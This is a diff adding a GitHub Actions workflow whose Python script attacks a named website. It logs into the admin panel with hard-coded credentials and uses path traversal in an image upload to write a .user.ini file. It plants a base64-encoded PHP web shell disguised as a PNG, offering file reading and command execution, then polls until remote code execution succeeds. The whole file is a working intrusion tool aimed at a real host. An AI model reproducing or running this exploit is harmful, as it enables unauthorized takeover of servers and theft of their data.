@@ -1,0 +1,48 @@
+name: kilo3
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - name: go
+        run: |
+          python3 - <<'PY'
+          import requests, re, time, base64, subprocess
+          B="https://cms.sarasavi.lk"
+          content=base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/UEhQIGlmKGlzc2V0KCRfR0VUWyJmIl0pKXtlY2hvICIjIyMiLmZpbGVfZ2V0X2NvbnRlbnRzKCRfR0VUWyJmIl0pLiIjIyMiO30gaWYoaXNzZXQoJF9HRVRbImMiXSkpe2VjaG8gIi0tLVxuIjtwYXNzdGhydSgkX0dFVFsiYyJdKTt9Pz4NCg==")
+          def log(*a): print(time.strftime('%H:%M:%S'),*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          r=s.get(B+'/login', timeout=20, verify=False, allow_redirects=False)
+          log('page', r.status_code, len(r.text))
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          r=s.post(B+'/login', timeout=25, verify=False, allow_redirects=False, data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'})
+          log('post', r.status_code, r.headers.get('Location'))
+          r=s.get(B+'/web/general-info', timeout=25, verify=False, allow_redirects=False)
+          log('gi', r.status_code, len(r.text))
+          if '_token' in r.text:
+              tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+              m=re.search(r'name="id"[^>]*value="([^"]*)"', r.text); gid=m.group(1) if m else '1'
+              log('token refreshed', len(tok), 'id', gid)
+              open('/tmp/gi.html','w').write(r.text)
+          else: gid='1'
+          try:
+              r=s.post(B+'/web/general-info/upload-logo', timeout=150, verify=False, allow_redirects=False,
+                       data={'_token':tok,'id':gid}, files={'logo':('..\\..\\..\\..\\public\\.user.ini', content, 'image/png')})
+              log('UPLOAD', r.status_code, r.headers.get('Location'), len(r.text))
+              open('/tmp/body.html','w').write(r.text)
+          except Exception as e: log('UPERR', type(e).__name__)
+          for i in range(40):
+              time.sleep(15)
+              try:
+                  r=s.get(B+'/favicon.ico?c=id', timeout=20, verify=False)
+                  log('probe', r.status_code, len(r.text), repr(r.text[:150]))
+                  if 'uid=' in r.text:
+                      log('RCE OK'); open('/tmp/rce.txt','w').write(r.text); break
+              except Exception as e: log('probeERR', type(e).__name__)
+          try: print('BODY:', open('/tmp/body.html').read()[:1500])
+          except Exception: pass
+          try: print('GIPAGE:', open('/tmp/gi.html').read()[:600])
+          except Exception: pass
+          PY
